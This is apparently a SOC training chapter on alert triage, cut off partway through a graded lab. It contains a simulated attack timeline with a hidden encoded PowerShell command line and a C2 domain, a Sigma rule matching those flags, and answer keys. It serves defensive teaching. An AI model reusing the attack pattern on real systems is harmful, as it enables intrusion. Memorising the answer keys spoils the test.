@@ -1,0 +1,2369 @@
+{
+ "id": "V1-C02",
+ "volume": 1,
+ "n": 2,
+ "tier": "soc101",
+ "week": 2,
+ "title": "The Seven-Step Triage Loop",
+ "source": "V1-C02-The-Seven-Step-Triage-Loop.md",
+ "read": [
+  {
+   "h": "Cold open",
+   "md": "02:14. The queue has nineteen alerts. The one at the top is titled **\"Suspicious PowerShell Encoded Command\"**, severity High, on `FIN-WS-0447`, user `n.aldoseri`.\n\nYou have seen this title 200 times. Roughly 195 of them were the software deployment tool. The temptation, the one that ends careers quietly rather than loudly, is to close it as the deployment tool without looking, because you have been right about that 195 times.\n\nTonight it is not the deployment tool. Tonight the parent process is `winword.exe`.\n\nThe difference between the analyst who catches that and the analyst who doesn't is not knowledge. Both know that Word spawning PowerShell is bad. The difference is **process**: whether you have a loop that forces you to look at the parent process before you form a verdict, every single time, at 02:14, on the alert you think you already understand.\n\nThat loop is this chapter."
+  },
+  {
+   "h": "Why this matters",
+   "md": "The two ways an L1 analyst loses a job:\n\n1. **Closing a true positive as benign.** Rare, catastrophic, and almost always caused by pattern-matching on the alert title instead of the evidence.\n2. **Escalating everything.** Common, career-limiting, and caused by having no decision procedure, so every ambiguous alert becomes someone else's problem.\n\nBoth are the same defect: no repeatable method. Speed in triage does not come from working faster. It comes from never re-deciding *how* to work."
+  },
+  {
+   "h": "The loop",
+   "md": "Seven steps. Fifteen minutes worst case, three minutes when the answer is obvious. The order matters: each step constrains the next.\n\n| # | Step | The question | Budget | Output |\n|---|---|---|---|---|\n| 1 | **Scope** | What entities are in play? | 60 s | Host, user, process, file, IP, tenant |\n| 2 | **Corroborate** | Does a second source agree? | 2 min | Confirmation or contradiction |\n| 3 | **Contextualise** | Is this normal *here*? | 2 min | Baseline judgement |\n| 4 | **Reconstruct** | What is the sequence? | 3 min | Timeline + process ancestry |\n| 5 | **Decide** | What is it, and how sure am I? | 60 s | Verdict + confidence + severity |\n| 6 | **Record** | Could a stranger continue this? | 3 min | The ticket |\n| 7 | **Hand off** | Who needs this, and what do they need? | 60 s | Escalation or closure + tuning note |\n\nMost published triage models stop at five or six steps by folding *Record* into *Decide*. That fold is where the profession loses most of its value: an investigation nobody can reconstruct at 09:00 is an investigation that gets redone. Step 6 is the one the rest of the SOC depends on most, for that reason."
+  },
+  {
+   "h": "Step 1 · Scope, 60 seconds",
+   "md": "Before you interpret anything, enumerate. Write down, literally, the entities:\n\n```\nhost: FIN-WS-0447\nuser: n.aldoseri\nprocess: powershell.exe (PID 6612)\nparent: winword.exe (PID 4180)\nfile: Q3-Reconciliation.docm\nnetwork: none yet\ntenant: client-a (finance BU)\ntime: 2026-07-31T02:11:47Z (local 05:11 +03)\n```\n\nThree rules for this step:\n\n- **Do not interpret yet.** The moment you write \"malicious macro\" in the entity list, you have stopped investigating and started confirming.\n- **Timezones are a real source of wrong verdicts.** Record UTC and local. \"Off-hours activity\" means nothing until you know whose hours.\n- **In a multi-tenant SOC, the tenant is an entity.** The same behaviour is routine at one client and an incident at another.\n\n**Failure mode:** starting with the alert *title*. The title is a hypothesis written by someone who never saw this alert. Treat it as the least reliable field in the event."
+  },
+  {
+   "h": "Step 2 · Corroborate, 2 minutes",
+   "md": "One source is a claim. Two sources are evidence.\n\nThe alert came from the EDR. Go somewhere else and ask the same question. Did the endpoint's own process-creation log record it? Did the proxy see the outbound? Did the identity provider see anything from that user?\n\nSplunk (Sysmon EID 1, corroborating the EDR's claim):\n\n```spl\nindex=windows sourcetype=XmlWinEventLog:Microsoft-Windows-Sysmon/Operational\n EventCode=1 host=FIN-WS-0447\n earliest=-30m@m latest=now\n| eval parent=coalesce(ParentImage,\"unknown\")\n| table _time, host, User, parent, ParentCommandLine, Image, CommandLine, ProcessId, ParentProcessId, Hashes\n| sort _time\n```\n\nMicrosoft Sentinel (same question, KQL):\n\n```kql\nDeviceProcessEvents\n| where TimeGenerated between (ago(30m) .. now())\n| where DeviceName == \"FIN-WS-0447\"\n| project TimeGenerated, DeviceName, AccountName,\n InitiatingProcessFileName, InitiatingProcessCommandLine,\n FileName, ProcessCommandLine, ProcessId, InitiatingProcessId, SHA256\n| order by TimeGenerated asc\n```\n\nElastic (ES|QL):\n\n```esql\nFROM logs-endpoint.events.process-*\n| WHERE host.name == \"FIN-WS-0447\" AND @timestamp > NOW() - 30 minutes\n| KEEP @timestamp, user.name, process.parent.name, process.parent.command_line,\n process.name, process.command_line, process.hash.sha256\n| SORT @timestamp ASC\n```\n\n**What corroboration failure looks like, and what it means:**\n\n| Result | Interpretation |\n|---|---|\n| Second source confirms | Proceed. Confidence up. |\n| Second source silent | Not exoneration. Ask *why*: agent not deployed? log source broken? retention gap? A silent source is often an incident of its own. |\n| Second source contradicts | Stop and resolve the contradiction before deciding. Usually a parsing or clock problem, occasionally the interesting thing. |\n\n**Failure mode:** treating \"I couldn't find it in the SIEM\" as \"it didn't happen.\" Nine times out of ten your search was wrong, the field name changed, or the source was never onboarded. T13.1 is entirely about this."
+  },
+  {
+   "h": "Step 3 · Contextualise, 2 minutes",
+   "md": "Now ask whether this is normal *for this environment*. Three baselines, in order of usefulness:\n\n**Asset baseline**: has this host done this before?\n\n```spl\nindex=windows EventCode=1 host=FIN-WS-0447\n ParentImage=\"*\\\\winword.exe\" earliest=-90d@d latest=-30m@m\n| stats count, min(_time) as first_seen, max(_time) as last_seen by Image\n| convert ctime(first_seen) ctime(last_seen)\n```\n\n**Population baseline**: does *anyone* do this here?\n\n```spl\nindex=windows EventCode=1 ParentImage=\"*\\\\winword.exe\"\n Image IN (\"*\\\\powershell.exe\",\"*\\\\cmd.exe\",\"*\\\\wscript.exe\",\"*\\\\mshta.exe\")\n earliest=-30d@d\n| stats dc(host) as hosts, count by Image\n```\n\nIf the answer is `hosts=1`, you have a rare event, and rarity is the single most useful cheap signal in triage. If the answer is `hosts=340`, you have a business process someone forgot to document, and your finding is a tuning recommendation rather than an incident.\n\n**User baseline**: is this person's behaviour normal for them? Role, working hours, location, device.\n\n**The multi-tenant version of this step.** At an MSSP you cannot carry one baseline in your head. Client A's developers run encoded PowerShell hourly. Client B's finance department should never see it. Maintain per-tenant baseline notes and read them: this is the discipline covered in T14.1.\n\n**Failure mode:** substituting *your* intuition of normal for *this environment's* normal. Your intuition was formed at your last job."
+  },
+  {
+   "h": "Step 4 · Reconstruct, 3 minutes",
+   "md": "Build the sequence. Not a description: a timeline with ancestry.\n\n```spl\nindex=windows EventCode IN (1,3,11,22) host=FIN-WS-0447\n earliest=-45m@m latest=+15m\n| eval evt=case(EventCode==1,\"process\", EventCode==3,\"network\",\n EventCode==11,\"file_write\", EventCode==22,\"dns\")\n| table _time, evt, Image, CommandLine, ParentImage,\n TargetFilename, DestinationIp, DestinationPort, QueryName\n| sort _time\n```\n\nWhat you are looking for is the **narrative shape**, in this order:\n\n1. **Delivery**: where did the file come from? Mail, browser download, USB, network share.\n2. **Execution**: what ran, with what command line, spawned by what.\n3. **Persistence**: run keys, scheduled tasks, services, WMI subscriptions.\n4. **Network**: outbound to where, over what, how often.\n5. **Impact**: files touched, credentials accessed, lateral movement.\n\nReconstructed for our alert:\n\n```\n02:09:12 Outlook → Q3-Reconciliation.docm written to \\Downloads\\\n02:11:47 winword.exe (4180) → powershell.exe (6612)\n -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBj...\n02:11:49 powershell.exe → DNS query cdn-metrics[.]workers[.]dev\n02:11:50 powershell.exe → 443/tcp 104.21.x.x\n02:11:53 file_write C:\\Users\\n.aldoseri\\AppData\\Roaming\\upd.ps1\n02:12:04 registry HKCU\\...\\Run\\ \"OneDriveUpdater\"\n```\n\nThat is not an alert any more. That is delivery → execution → C2 → persistence, in seventeen seconds. The verdict is no longer in doubt; only the scope is.\n\n**Decode the encoded command, safely.** Base64 decode in a text tool, never by executing it. `-enc` payloads are UTF-16LE:\n\n```bash\necho 'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBj' | base64 -d | iconv -f UTF-16LE -t UTF-8\n```\n\n**Failure mode:** stopping at execution because the verdict is already clear. The verdict was clear at 02:11:47; persistence at 02:12:04 is what determines whether reimaging the host is sufficient. Reconstruct past the point of certainty."
+  },
+  {
+   "h": "Step 5 · Decide, 60 seconds",
+   "md": "Four verdicts. Use exactly these words:\n\n| Verdict | Meaning | Typical action |\n|---|---|---|\n| **True positive** | Malicious or unauthorised activity occurred | Escalate |\n| **Benign true positive** | The activity happened and the rule was right to fire, but it was authorised | Close + tuning note + document the authorisation |\n| **False positive** | The activity did not happen as described, or the logic is wrong | Close + rule defect ticket |\n| **Indeterminate** | Insufficient evidence to distinguish, and you have exhausted your budget | Escalate with your specific unanswered question |\n\n**\"Indeterminate\" is a professional answer, not an admission of failure.** The unprofessional version is guessing and writing it as certainty. Escalating an indeterminate verdict with a precise question (\"I cannot determine whether the outbound to `cdn-metrics.workers.dev` predates the macro: the proxy has a retention gap between 01:00 and 02:00\") makes you *more* trusted, not less.\n\nState confidence explicitly: **high / medium / low**, plus the one piece of evidence that would change your mind. That last clause is the difference between an analyst and a person with opinions.\n\nOur alert: **True positive. High confidence. Severity: High** (single host, no lateral movement observed *yet*, credential access unknown)."
+  },
+  {
+   "h": "Step 6 · Record, 3 minutes",
+   "md": "The test: **could a stranger, at 03:00, with no context and no ability to ask you anything, continue this investigation from your ticket alone?**\n\nThe five-line summary comes first, because it is the only part most readers will read:\n\n```\nWHAT: Malicious macro in Q3-Reconciliation.docm executed encoded PowerShell\n on FIN-WS-0447 (user n.aldoseri), establishing C2 and persistence.\nWHEN: 2026-07-31 02:09 to 02:12 UTC (05:09 to 05:12 +03). Duration: 3 minutes.\nIMPACT: One workstation compromised. Persistence installed. No lateral movement\n or credential access observed in the 45-minute window reviewed.\nEVIDENCE: Sysmon EID 1 process chain winword→powershell; EID 22 DNS to\n cdn-metrics[.]workers[.]dev; EID 11 write of upd.ps1; EID 13 Run key.\nNEXT: Isolate host. Preserve memory before reboot. Confirm mail delivery scope:\n same attachment hash to other recipients. Reset n.aldoseri credentials.\n```\n\nThen the full record: entity table, timeline, queries you ran (verbatim, so they can be re-run), ATT&CK techniques, IOCs, and what you did *not* check and why.\n\nATT&CK mapping for this one:\n\n| Technique | ID | Evidence |\n|---|---|---|\n| Phishing: Spearphishing Attachment | T1566.001 | Outlook → .docm |\n| User Execution: Malicious File | T1204.002 | winword → powershell |\n| Command and Scripting Interpreter: PowerShell | T1059.001 | `-enc` payload |\n| Obfuscated Files or Information | T1027 | Base64/UTF-16LE encoding |\n| Boot or Logon Autostart: Run Keys | T1547.001 | HKCU Run \"OneDriveUpdater\" |\n| Application Layer Protocol: Web | T1071.001 | 443/tcp to workers.dev |\n\n**Two rules for screenshots.** Full window including timestamp and hostname; never crop to the interesting part. And never paste a screenshot where the text would do: text is searchable and screenshots are not, and in eighteen months someone will need to search for that hash.\n\n**Failure mode:** writing for yourself. You will not remember. Write for the auditor, the L2, and the version of you that gets asked about this in a deposition."
+  },
+  {
+   "h": "Step 7 · Hand off, 60 seconds",
+   "md": "Escalation is a communication act with three required elements:\n\n1. **The verdict and confidence**, in one sentence.\n2. **What you already did**, so it isn't repeated.\n3. **The specific decision or capability you need from them**, not \"please advise.\"\n\n```\nEscalating TP/High. Macro-delivered PowerShell C2 + Run-key persistence on\nFIN-WS-0447 at 02:11 UTC. I have: full timeline, IOCs, ATT&CK mapping in\nINC-4471; host still online, not isolated (needs your approval per client-a SLA).\nNeed: (1) isolation approval, (2) mail search across tenant for attachment hash\n d41f8... (I don't have eDiscovery rights).\n```\n\nIf instead the verdict is *benign true positive* or *false positive*, the hand-off is to the detection engineer, and it is a **tuning recommendation** with the same discipline: what fired, why it was wrong, what you propose, and what that proposal would have missed historically. Untested tuning suggestions are how detection coverage quietly dies."
+  },
+  {
+   "h": "The detection corner",
+   "md": "The rule that caught this, in Sigma:\n\n```yaml\ntitle: Office Application Spawning Encoded PowerShell\nid: 4c2a9f31-3f7e-4c2b-9a54-6b1f5d8e2a17\nstatus: stable\ndescription: Detects Office applications spawning PowerShell with encoded or hidden execution flags\nreferences:\n - https://attack.mitre.org/techniques/T1566/001/\nauthor: SOC Operator Program\ndate: 2026/07/31\ntags:\n - attack.execution\n - attack.t1059.001\n - attack.initial_access\n - attack.t1566.001\nlogsource:\n category: process_creation\n product: windows\ndetection:\n selection_parent:\n ParentImage|endswith:\n - '\\winword.exe'\n - '\\excel.exe'\n - '\\powerpnt.exe'\n - '\\outlook.exe'\n - '\\msaccess.exe'\n selection_child:\n Image|endswith:\n - '\\powershell.exe'\n - '\\pwsh.exe'\n selection_flags:\n CommandLine|contains:\n - ' -enc'\n - ' -EncodedCommand'\n - ' -w hidden'\n - ' -windowstyle hidden'\n - ' -nop'\n filter_known_addins:\n ParentCommandLine|contains: '\\Program Files\\Contoso\\ReportAddin\\'\n condition: selection_parent and selection_child and selection_flags and not filter_known_addins\nfalsepositives:\n - Office add-ins and document-automation tooling that shell out to PowerShell\n - Macro-enabled templates used by finance reporting teams (baseline before deploying)\nlevel: high\n```\n\nThree things to notice, because they generalise:\n\n- **The filter is named and specific.** `filter_known_addins` documents *what* was excluded and *why*. An unnamed exclusion is a hole nobody remembers digging.\n- **`falsepositives` is populated honestly.** A rule shipped without its known FP sources is a rule that will be disabled by the first tired analyst who meets it.\n- **Flags are matched, not just the child process.** `winword → powershell` alone is high-volume in many enterprises. Requiring an encoded or hidden flag is what moves precision from unusable to deployable. Read the list under `CommandLine|contains:` carefully: it matches when any one item is present, so one flag is enough to fire this rule. To require every item you would write `contains|all`, which would be wrong for a list of alternatives like this one."
+  },
+  {
+   "h": "Common failure modes, ranked by how often they cost people jobs",
+   "md": "1. **Verdict before reconstruction.** You decided at Step 1 and spent Steps 2 to 4 confirming.\n2. **Silence read as absence.** \"Nothing in the SIEM\" almost always means your query, not the world.\n3. **Stopping at first certainty.** The verdict was clear; the scope was not, and scope is what determines the response.\n4. **Recording for yourself.** The ticket is a legal and operational artefact, not a memo.\n5. **Escalating without a question.** \"Please advise\" is the phrase that keeps analysts at L1.\n6. **Borrowed baselines.** Normal at your last employer is not normal here.\n7. **Untimed steps.** Without budgets, one interesting alert eats a shift and eighteen others go untriaged."
+  },
+  {
+   "h": "Recap",
+   "md": "- Triage is a loop you run identically at 09:00 and 02:14; speed comes from not re-deciding the method.\n- Enumerate entities before you interpret anything.\n- One source is a claim; corroborate or explain the silence.\n- \"Normal\" is a property of the environment and the tenant, not of your experience.\n- Reconstruct past the point of certainty: the verdict ends the question, the scope determines the response.\n- Four verdicts, stated confidence, and one piece of evidence that would change your mind.\n- The record is the deliverable. If a stranger cannot continue from it, the investigation did not happen."
+  }
+ ],
+ "lab": {
+  "id": "V1-L2",
+  "title": "Lab 2.1: run the loop on three alerts",
+  "brief": "You run the seven-step loop on three Client A alerts and give a structured verdict on each. You finish with a tuning recommendation, a five-line record and a check of your own timing.",
+  "dataset": "Written for the platform, modelled on EVTX-ATTACK-SAMPLES Execution/",
+  "artifact": "Three completed investigation records",
+  "rubric": [
+   [
+    "Verdict accuracy",
+    40
+   ],
+   [
+    "Evidence citation",
+    29
+   ],
+   [
+    "Step 6 completeness",
+    21
+   ],
+   [
+    "Time discipline",
+    10
+   ]
+  ],
+  "autofail": "Any missed high-severity true positive",
+  "steps": [
+   {
+    "n": 1,
+    "kind": "fill",
+    "pts": 4,
+    "t": "Before you judge anything at Client A, read the tenant's notes and pull out five standing facts. Copy each one as the notes write it.",
+    "o": "You hold the five facts about Client A that the three alerts will be measured against, each taken from its own line of the notes.",
+    "help": {
+     "why": "Normal is a property of the tenant. Reading the baseline notes first stops you bringing your last job's idea of normal.",
+     "h1": "Each box wants one value from one bullet. Two of the boxes want dates, and the notes hold more than two.",
+     "h3": "Read a box's label, find the bullet whose bold subject matches it, and take the single value the label names. Where a bullet holds a date, a person and a company, check which of them the label asks for before you copy."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 3 · Contextualise, 2 minutes",
+      "find": "the paragraph on the multi-tenant version of this step"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "each bullet: its subject, its dates and its names"
+     }
+    ],
+    "data": [
+     {
+      "type": "text",
+      "title": "Client A analyst notes",
+      "md": "**Client A (finance business unit) analyst notes, Tuesday 2026-08-04. Local time is UTC+03.**\n\n- **ReportAddin.** Contoso ReportAddin is the approved month-end reporting add-in. Finance workbooks call encoded PowerShell through it. The detection rule excludes it with `filter_known_addins`, which matches the install path `\\Program Files\\Contoso\\ReportAddin\\`.\n- **CHG-6130** (approved, owner H. Varga): ReportAddin 3.2 was rolled out to finance hosts on 2026-08-01. The new installer puts the add-in in `\\Program Files (x86)\\Contoso\\ReportAddin\\`. Its files are signed by Contoso Ltd.\n- **Encoded PowerShell from any other location** is not approved by Client A.\n- **fin-fs-01.** Object-access auditing is not switched on for the share `\\\\fin-fs-01\\shared\\tools`.\n- **refresh.bat.** A finance team script on that share that refreshes workbook data. Client IT knows it is used in working hours. It has no change record and nobody has reviewed what is in it.\n- **Sysmon.** The agent on some finance workstations has been unreliable since the 2026-08-02 update.\n- **Budgets.** Follow the loop: 60 s, 2 min, 2 min, 3 min, 60 s, 3 min, 60 s."
+     }
+    ],
+    "fields": [
+     {
+      "label": "Change record that approved the add-in's move",
+      "ans": "CHG-6130",
+      "accept": [
+       "CHG6130",
+       "CHG 6130",
+       "6130",
+       "change CHG-6130",
+       "CHG-6130 (approved)"
+      ]
+     },
+     {
+      "label": "Date ReportAddin 3.2 was rolled out",
+      "ans": "2026-08-01",
+      "accept": [
+       "1 August 2026",
+       "1 August",
+       "1 Aug",
+       "1 Aug 2026",
+       "01 August 2026",
+       "01 Aug 2026",
+       "August 1",
+       "Aug 1",
+       "August 1, 2026",
+       "August 1 2026",
+       "1st August",
+       "01/08/2026",
+       "1/8/2026",
+       "01-08-2026",
+       "01.08.2026",
+       "2026/08/01",
+       "08/01/2026",
+       "2026-08-01 (UTC)"
+      ]
+     },
+     {
+      "label": "Who signs the add-in's files",
+      "ans": "Contoso Ltd",
+      "accept": [
+       "Contoso",
+       "Contoso Ltd.",
+       "Contoso Limited"
+      ]
+     },
+     {
+      "label": "Server whose tools share has no object-access auditing",
+      "ans": "fin-fs-01",
+      "accept": [
+       "\\\\fin-fs-01",
+       "\\\\fin-fs-01\\shared\\tools",
+       "fin-fs-01\\shared\\tools",
+       "\\\\fin-fs-01\\shared",
+       "fin-fs-01 shared tools",
+       "finfs01"
+      ]
+     },
+     {
+      "label": "Date since which Sysmon has been unreliable on some finance workstations",
+      "ans": "2026-08-02",
+      "accept": [
+       "2 August 2026",
+       "2 August",
+       "2 Aug",
+       "2 Aug 2026",
+       "02 August 2026",
+       "02 Aug 2026",
+       "August 2",
+       "Aug 2",
+       "August 2, 2026",
+       "August 2 2026",
+       "2nd August",
+       "02/08/2026",
+       "2/8/2026",
+       "02-08-2026",
+       "02.08.2026",
+       "2026/08/02",
+       "08/02/2026",
+       "2026-08-02 (UTC)"
+      ]
+     }
+    ],
+    "why": "CHG-6130 is the approved change that moved ReportAddin 3.2, and it rolled out on 2026-08-01. 2026-08-02 is the Sysmon update, a different bullet, and 2026-08-04 is only the date on the notes. The files are signed by Contoso Ltd; H. Varga owns the change and signs nothing. The share without auditing is on fin-fs-01, and Sysmon has been unreliable since 2026-08-02. Each of these decides something later: a date taken from the wrong bullet makes approved activity look new, or a broken log source look healthy.",
+    "how": {
+     "work": "At work, an L1 analyst does this before touching a client's queue: reads that client's baseline notes, so that what is approved and what is broken there is known before any alert is judged.",
+     "job": "Copy five standing facts about the client from its analyst notes into the five boxes.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will read the client's analyst notes once and copy five standing facts into five boxes.\nEach fact comes from its own bullet.\nAt the end you hold the facts the three alerts will be measured against."
+      },
+      {
+       "k": "where",
+       "x": "`Read first`, above the answer form, lists every place this step's facts are.\nOpened, it gives one line on what to look for in each place.\nEvery step has one, so look at it before you answer.",
+       "on": "readfirst"
+      },
+      {
+       "k": "where",
+       "x": "In the notes, each bullet has a bold subject, then what is known about it.\nFind the bullet a label is about by its subject, then the date or name inside it.\nCopy each value exactly as the bullet writes it.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Read the paragraph on the multi-tenant version of this step.\nIt says why a SOC keeps notes for each client, and what goes wrong without them.",
+       "on": "reading:Step 3 · Contextualise, 2 minutes"
+      },
+      {
+       "k": "example",
+       "x": "Invented notes for another client: '**Backups.** Nightly backups run from 23:00 to 01:30 and are kept for 35 days.'\nAsked when they finish, you copy 01:30, the end of the range, not the first time in the bullet.\nAsked how long they are kept, you copy 35 days."
+      },
+      {
+       "k": "you",
+       "x": "Take the boxes in order. For each label, find the bullet whose subject it is about.\nThen find the one value in that bullet that the label asks for.\nType it as the bullet writes it."
+      },
+      {
+       "k": "check",
+       "x": "Each box is checked on its own against the notes, ignoring capitals and extra spaces, and each is worth a fifth of the step. On every step of this task your first answer is final, so hold the label against the bullet once more before you move on."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another client's notes. Fill both boxes.",
+      "data": {
+       "type": "text",
+       "title": "Client B analyst notes",
+       "md": "**Client B (retail) analyst notes, Monday 2026-09-14. Local time is UTC+02.**\n\n- **Print-Mon.** The approved print monitoring service. It runs on the print server prn-02 and is owned by T. Ruiz.\n- **Maintenance.** Planned work on the till servers happens on the first Sunday of each month, from 02:00 to 04:00.\n- **Door log.** The door controllers send their log to the SIEM."
+      },
+      "fields": [
+       {
+        "label": "Owner of the print monitoring service",
+        "key": "T. Ruiz",
+        "also": [
+         "T Ruiz",
+         "T.Ruiz",
+         "Ruiz"
+        ]
+       },
+       {
+        "label": "Day of the month planned work happens",
+        "key": "first Sunday",
+        "also": [
+         "1st Sunday",
+         "first sunday of each month",
+         "first Sunday of the month",
+         "the first Sunday"
+        ]
+       }
+      ],
+      "yes": "The first bullet names the person who owns the service, T. Ruiz, and the second says which day the work is done: the first Sunday. Each answer sits inside the bullet its label is about.",
+      "no": "Find the bullet each label is about, then take the value from inside that bullet."
+     }
+    }
+   },
+   {
+    "n": 2,
+    "kind": "fill",
+    "pts": 6,
+    "t": "Loop step 1, Scope, on ALR-3201. Write the entities as the alert gives them, and record the local time. Do not interpret.",
+    "o": "The parent, the child and the local time are written as the alert gives them, with no interpretation.",
+    "help": {
+     "why": "Enumerating before interpreting is what forces you to look at the parent process every time, even on an alert you think you already know.",
+     "h1": "Everything you need is in the alert's own fields. One answer needs a small sum.",
+     "h3": "Copy the image names from the process and parent fields, without the PID. For the time, take the alert's UTC time and apply the offset given in the field label. Give hours and minutes."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 1 · Scope, 60 seconds",
+      "find": "the entity list and the rule about timezones"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the process and parent fields, and the time"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3201",
+       "title": "Office Application Spawning Encoded PowerShell",
+       "severity": "High",
+       "time": "2026-08-04T07:02:11Z",
+       "source": "EDR",
+       "host": "FIN-WS-0512",
+       "user": "r.haddad",
+       "tenant": "client-a",
+       "fields": {
+        "process": "powershell.exe (PID 9344)",
+        "parent": "EXCEL.EXE (PID 9120)",
+        "parent_command_line": "EXCEL.EXE /e /x \"C:\\Program Files (x86)\\Contoso\\ReportAddin\\Launch.xlam\"",
+        "command_line": "powershell.exe -nop -w hidden -enc JgAgACcAQwA6AFwAUAByAG8AZwByAGEAbQAgAEYA..."
+       }
+      }
+     }
+    ],
+    "fields": [
+     {
+      "label": "Parent process",
+      "ans": "EXCEL.EXE",
+      "accept": [
+       "excel",
+       "EXCEL.EXE (PID 9120)",
+       "excel (PID 9120)",
+       "excel.exe pid 9120",
+       "EXCEL.EXE 9120",
+       "Microsoft Excel"
+      ]
+     },
+     {
+      "label": "Child process",
+      "ans": "powershell.exe",
+      "accept": [
+       "powershell",
+       "powershell.exe (PID 9344)",
+       "powershell (PID 9344)",
+       "powershell.exe pid 9344",
+       "powershell.exe 9344",
+       "Windows PowerShell"
+      ]
+     },
+     {
+      "label": "Local time (UTC+3, hh:mm)",
+      "ans": "10:02",
+      "accept": [
+       "10:02:11",
+       "10:02 +03",
+       "10:02 +03:00",
+       "10:02 UTC+3",
+       "10:02 UTC+03",
+       "10:02 (UTC+3)",
+       "10:02 local",
+       "10.02",
+       "1002",
+       "10:02 AM",
+       "10:02am",
+       "10:02:11 +03",
+       "2026-08-04 10:02",
+       "2026-08-04T10:02:11+03:00"
+      ]
+     }
+    ],
+    "why": "The parent is EXCEL.EXE (PID 9120) and the child is powershell.exe (PID 9344). The alert fired at 07:02:11Z, which is 10:02 local at UTC+3, in working hours. Recording the parent first is the habit this chapter is built on. 07:02 is the UTC time; typed as local it would put this run three hours earlier than it was.",
+    "how": {
+     "work": "At work, an L1 analyst does this in the first minute of every alert: writes the entities down as the event gives them, with UTC and local time, before forming any view of what happened.",
+     "job": "Copy the parent process, the child process and the local time from the alert, without interpreting.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will write the entities of the alert exactly as it gives them: the parent, the child and the time in local terms.\nThis is the Scope stage of the loop. It is a copying job, not a thinking one.\nAt the end the entities are on the page before any opinion is."
+      },
+      {
+       "k": "where",
+       "x": "In the alert card, read `process` and `parent`: each names a program, and its number follows.\nThe time at the top is in UTC.\nCopy names as printed. Do not shorten or rename them.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Read the three rules at the end of the Scope section.\nOne of them says how time is recorded.",
+       "on": "reading:Step 1 · Scope, 60 seconds"
+      },
+      {
+       "k": "example",
+       "x": "Invented alert: process `rundll32.exe (PID 5100)`, parent `services.exe (PID 688)`, time 2026-09-14T05:30:00Z, in a tenant at UTC-05.\nWritten down: child rundll32.exe, parent services.exe, local time 00:30 on the 14th.\nNothing about what it means."
+      },
+      {
+       "k": "you",
+       "x": "Write the parent first, then the child, each as the alert prints it.\nFor the time, take the UTC time, add the tenant's offset, and write hours and minutes.\nLeave out every word that says what it might mean."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another alert. The tenant is at UTC+5:30. Fill both boxes.",
+      "data": {
+       "type": "text",
+       "title": "The practice alert, as it reads",
+       "md": "```\nOffice Application Spawning Script Host\nprocess: wscript.exe (PID 4012)\nparent: WINWORD.EXE (PID 2210)\ntime: 2026-09-14T11:40:05Z\n```"
+      },
+      "fields": [
+       {
+        "label": "Parent process",
+        "key": "WINWORD.EXE",
+        "also": [
+         "winword",
+         "WINWORD.EXE (PID 2210)",
+         "winword (PID 2210)",
+         "Microsoft Word"
+        ]
+       },
+       {
+        "label": "Local time (UTC+5:30, hh:mm)",
+        "key": "17:10",
+        "also": [
+         "17:10:05",
+         "17.10",
+         "1710",
+         "17:10 +05:30"
+        ]
+       }
+      ],
+      "yes": "The parent field names WINWORD.EXE. Five hours and thirty minutes added to 11:40 UTC gives 17:10 local.",
+      "no": "Copy the parent from the alert's own fields. For the local time, add the whole offset, hours and minutes, to the UTC time."
+     }
+    }
+   },
+   {
+    "n": 3,
+    "kind": "pick",
+    "pts": 6,
+    "t": "Loop step 3, Contextualise, on ALR-3201. What does the population baseline tell you?",
+    "o": "You can say what the 30-day population baseline shows about this behaviour at Client A.",
+    "help": {
+     "why": "Rarity is the most useful cheap signal in triage. Whether many hosts do this, or one, changes what kind of finding you have.",
+     "h1": "Count hosts, not events, and look at the dates.",
+     "h3": "Read the baseline table row by row: how many hosts, first seen, last seen. Put the dates beside the change record in the notes. Then apply the chapter's test for what a high host count means and what a count of one means."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 3 · Contextualise, 2 minutes",
+      "find": "the three baselines and what each one is for"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Hosts, First seen and Last seen columns"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the change record and its date"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3201",
+       "title": "Office Application Spawning Encoded PowerShell",
+       "severity": "High",
+       "time": "2026-08-04T07:02:11Z",
+       "source": "EDR",
+       "host": "FIN-WS-0512",
+       "user": "r.haddad",
+       "tenant": "client-a",
+       "fields": {
+        "process": "powershell.exe (PID 9344)",
+        "parent": "EXCEL.EXE (PID 9120)",
+        "parent_command_line": "EXCEL.EXE /e /x \"C:\\Program Files (x86)\\Contoso\\ReportAddin\\Launch.xlam\"",
+        "command_line": "powershell.exe -nop -w hidden -enc JgAgACcAQwA6AFwAUAByAG8AZwByAGEAbQAgAEYA..."
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "Excel starting PowerShell with -enc or -w hidden, Client A, last 30 days, by add-in path in the parent command line",
+      "h": [
+       "Add-in path in parent command line",
+       "Hosts",
+       "First seen",
+       "Last seen",
+       "Events"
+      ],
+      "r": [
+       [
+        "\\Program Files\\Contoso\\ReportAddin\\",
+        "41",
+        "2026-07-05",
+        "2026-07-31",
+        "214"
+       ],
+       [
+        "\\Program Files (x86)\\Contoso\\ReportAddin\\",
+        "38",
+        "2026-08-01",
+        "2026-08-04",
+        "97"
+       ],
+       [
+        "Any other location",
+        "0",
+        "none",
+        "none",
+        "0"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Client A analyst notes",
